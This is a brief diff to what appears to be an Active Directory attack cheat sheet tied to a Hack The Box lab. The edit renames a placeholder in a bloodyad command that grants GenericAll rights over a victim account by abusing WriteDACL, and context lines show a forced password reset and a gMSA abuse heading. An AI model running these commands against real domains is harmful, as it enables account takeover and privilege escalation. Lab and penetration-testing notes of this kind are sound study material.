@@ -74,7 +74,7 @@ net rpc password "TargetUser" "test@password123" -U "sequel.htb"/"ControlledUser
 ```
 ### Abusing WriteDACL
 ```
-bloodyad --host ip -d domain -u attacker -p pwd add genericAll victim attacker
+bloodyad --host ip -d domain -u controlled_user -p pwd add genericAll victim controlled_user
 ```
 ### Abuse read right over a Group Managed Service Account (gMSA)
 ```
